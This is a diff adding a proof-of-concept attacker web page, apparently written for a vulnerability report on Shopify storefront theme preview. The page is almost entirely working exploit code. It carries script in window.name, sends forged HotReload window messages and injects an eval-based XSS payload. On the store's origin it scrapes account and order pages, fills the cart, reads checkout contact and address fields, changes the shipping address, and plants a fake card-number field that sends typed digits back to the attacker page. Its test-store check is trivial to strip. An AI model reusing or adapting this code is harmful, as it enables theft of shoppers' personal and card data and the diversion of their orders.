@@ -1,0 +1,85 @@
+<!doctype html>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>PoC 3386: attacker page</title>
+<h3>Attacker's page (security test, own dev stores only)</h3>
+<p>Shows that the storefront's theme preview script takes a window message from any website. Fragment: #STORE,THEMEID,attack|control</p>
+<button id="go" style="font-size:20px;padding:12px">Open the store</button>
+<pre id="log" style="white-space:pre-wrap;font-size:16px;line-height:1.5"></pre>
+<script>
+const [store, theme, mode] = location.hash.slice(1).split(',');
+const log = s => document.getElementById('log').textContent += s + '\n';
+if (!/^xenoids-sh4-[abc]$/.test(store)) { log('own test stores only'); throw 1; }
+const origin = 'https://' + store + '.myshopify.com';
+// This function runs on the STORE's origin. It travels in the window name.
+const CODE = '(' + (async () => {
+  if (self.zqran) return; self.zqran = 1;
+  const say = x => opener.postMessage({ zq: x }, '*'), S = t => new Promise(r => setTimeout(r, t));
+  const J = async u => new DOMParser().parseFromString(await (await fetch(u)).text(), 'text/html');
+  const T = e => e ? e.innerText.replace(/\s+/g, ' ').trim() : '';
+  say('script runs on ' + document.domain);
+  alert(document.domain);
+  // 1. customer account, if the store has classic accounts and the visitor is signed in
+  const a = await fetch('/account', { redirect: 'manual' });
+  if (a.status === 200) {
+    const d = await J('/account'), m = d.querySelector('main') || d.body;
+    m.querySelectorAll('script,style,svg').forEach(x => x.remove());
+    say('ACCOUNT /account: ' + m.textContent.replace(/\s+/g, ' ').trim().slice(0, 600));
+    const o = m.querySelector('a[href*="/account/orders/"]');
+    if (o) { const q = (await J(o.getAttribute('href'))), n = q.querySelector('main') || q.body; n.querySelectorAll('script,style,svg').forEach(x => x.remove()); say('ORDER PAGE: ' + n.textContent.replace(/\s+/g, ' ').trim().slice(0, 900)); }
+  } else say('no classic customer session');
+  // 2. cart; fill it if it is empty, so that a checkout exists
+  let c = await (await fetch('/cart.js')).json();
+  if (!c.item_count) {
+    const p = (await (await fetch('/products.json?limit=5')).json()).products.find(p => p.variants[0].available);
+    await fetch('/cart/add.js', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ items: [{ id: p.variants[0].id, quantity: 1 }] }) });
+    c = await (await fetch('/cart.js')).json(); say('cart was empty, script added: ' + c.items[0].title);
+  } else say('CART: ' + c.items.map(i => i.quantity + ' x ' + i.title).join(', '));
+  // 3. the real checkout in a full-window frame of the same origin
+  const f = document.createElement('iframe');
+  f.src = '/checkout'; f.style = 'position:fixed;inset:0;width:100%;height:100%;border:0;z-index:2147483647;background:#fff';
+  document.body.append(f); document.body.style.overflow = 'hidden';
+  const N = ['email', 'firstName', 'lastName', 'address1', 'city', 'postalCode', 'phone'];
+  const q = n => f.contentDocument && f.contentDocument.querySelector('input[name=' + n + ']');
+  const read = () => N.map(q).filter(e => e && e.value).map(e => e.name + '=' + e.value).join(', ');
+  const ready = async () => { for (let n = 0; n < 20; n++) { await S(1000); if (q('address1') && q('address1').value) break; } await S(1500); };
+  await ready();
+  history.replaceState(0, '', f.contentWindow.location.pathname);
+  if (read()) say('CHECKOUT FIELDS: ' + read());
+  else say('CHECKOUT TEXT: ' + T(f.contentDocument.querySelector('main') || f.contentDocument.body).slice(0, 600));
+  // 4. change where the parcel goes
+  if (q('address1')) {
+    const e = q('address1'); e.focus(); e.select();
+    f.contentDocument.execCommand('insertText', 0, 'Jalan Penyerang 99'); e.blur();
+    await S(6000); f.contentWindow.location.reload(); await S(3000); await ready();
+    say('AFTER CHANGE, checkout loaded again from the server: ' + read());
+  }
+  // 5. a field of our own inside the checkout's card section, openly labelled as a test
+  const t = [...f.contentDocument.querySelectorAll('iframe')].find(i => /pci\.shopifyinc\.com.*\/number/.test(i.src));
+  if (t) {
+    let b = t; while (b.parentElement && b.getBoundingClientRect().width < 300) b = b.parentElement;
+    const i = f.contentDocument.createElement('input'), r = t.getBoundingClientRect();
+    i.id = 'zq3386'; i.placeholder = 'Card number (zq3386 test field from the injected script)';
+    i.style = 'display:block;width:100%;box-sizing:border-box;height:48px;padding:0 11px;margin:0 0 10px;border:2px solid #d00;border-radius:8px;font:14px sans-serif';
+    const h = [...f.contentDocument.querySelectorAll('h2,h3')].find(x => /credit card|payment/i.test(x.textContent));
+    (h ? h.closest('section') || h.parentElement : b.parentElement).prepend(i);
+    i.addEventListener('input', () => say('TYPED IN CHECKOUT: ' + i.value));
+    i.scrollIntoView({ block: 'center' }); say('test card field placed in the checkout');
+  }
+}).toString() + ')()';
+const P = mode === 'control' ? '<i>zqcontrol</i>' : '<img src=x onerror=eval(self.name)>';
+let done = 0;
+addEventListener('message', e => { if (e.origin === origin && e.data && e.data.zq) { done = 1; log('from ' + new URL(e.origin).host + ': ' + e.data.zq); } });
+document.getElementById('go').onclick = () => {
+  const w = window.open(origin + '/?preview_theme_id=' + theme, CODE);
+  setTimeout(() => { w.location = origin + '/?sections=' + encodeURIComponent(P) + '&x;sections'; }, 4000);
+  log('store window opened');
+  let n = 0;
+  const t = setInterval(() => {
+    if (done || ++n > (mode === 'control' ? 1 : 4)) return clearInterval(t);
+    w.postMessage({ type: 'StorefrontMessage::HotReload', payload: {
+      version: '1', themeId: theme, type: 'update', sync: 'remote', key: 'sections/zq.liquid',
+      payload: { sectionNames: ['header'] } } }, origin);
+  }, 7000);
+};
+</script>
